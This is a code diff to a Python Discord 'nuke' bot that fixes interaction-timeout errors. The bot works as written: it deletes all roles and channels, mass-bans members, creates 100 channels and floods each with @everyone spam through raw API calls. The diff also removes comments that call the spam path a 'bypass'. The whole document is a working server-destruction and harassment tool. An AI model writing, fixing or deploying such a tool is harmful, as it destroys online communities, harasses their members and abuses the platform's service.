@@ -6,7 +6,6 @@ import discord
 from discord import app_commands
 from discord.ext import commands
 
-# --- THE MISSING VARIABLE ---
 DEFAULT_SPAM = """|| @everyone @here || 
 ⢠⣤⣤⠀⠀⠀⠀⠀⢠⣤⣤⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠰⣿⣿⡟⠛⠛⠛⢿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
@@ -39,10 +38,13 @@ class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
         self.bot = bot
 
     async def on_submit(self, interaction: discord.Interaction):
-        if self.confirm.value.upper() != "YES":
-            return await interaction.response.send_message("❌ Cancelled.", ephemeral=True)
-        
+        # DEFER IMMEDIATELY TO PREVENT 10062 ERROR
         await interaction.response.defer()
+        
+        if self.confirm.value.upper() != "YES":
+            await interaction.followup.send("❌ Cancelled.", ephemeral=True)
+            return
+        
         ban_enabled = self.ban.value.lower() == "yes"
         spam_text = self.custom_msg.value if self.custom_msg.value.strip() else DEFAULT_SPAM
         
@@ -78,11 +80,14 @@ class NukeBot(commands.Bot):
         bot_id = self.user.id
         owner_id = guild.owner_id
 
-        await interaction.channel.send(embed=discord.Embed(description="☢️ **NUKE INITIATED**", color=discord.Color.orange()))
+        # Use followup.send since we deferred earlier
+        try:
+            await interaction.followup.send(embed=discord.Embed(description="☢️ **NUKE INITIATED**", color=discord.Color.orange()))
+        except: pass
 
         counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
 
-        # 1. STRIP PERMISSIONS (Delete all roles concurrently)
+        # 1. STRIP PERMISSIONS (Delete all roles)
         async def delete_role(r):
             try:
                 await r.delete(reason="Nuked")
@@ -112,7 +117,7 @@ class NukeBot(commands.Bot):
                 except: pass
             await asyncio.gather(*(ban_member(m) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
 
-        # 5. SPAM (Raw HTTP bypass)
+        # 5. SPAM (Raw HTTP)
         async with aiohttp.ClientSession() as session:
             headers = {
                 "Authorization": f"Bot {self.http.token}",
@@ -126,7 +131,6 @@ class NukeBot(commands.Bot):
                             data = await resp.json()
                             ch_id = data["id"]
                             
-                            # Fire 15 messages
                             for _ in range(15):
                                 await session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json={
                                     "content": spam_text,
@@ -135,7 +139,6 @@ class NukeBot(commands.Bot):
                             counts["created"] += 1
                 except: pass
 
-            # Fire 100 channels in one go
             await asyncio.gather(*(create_and_spam(i) for i in range(100)))
 
         # 6. REPORT
@@ -155,9 +158,13 @@ bot = NukeBot()
 @bot.tree.command(name="nuke", description="Nuke this server")
 @app_commands.checks.has_permissions(administrator=True)
 async def nuke_cmd(interaction: discord.Interaction):
+    # DEFER IMMEDIATELY HERE TOO
+    await interaction.response.defer(ephemeral=True)
+    
     embed = discord.Embed(title="☢️ Nuke this server", description="Click to confirm.", color=discord.Color.red())
     view = NukeStartView(bot, interaction.user)
-    await interaction.response.send_message(embed=embed, view=view, ephemeral=True)
+    # USE FOLLOWUP
+    await interaction.followup.send(embed=embed, view=view, ephemeral=True)
 
 if __name__ == "__main__":
     bot.run(os.environ["DISCORD_TOKEN"])
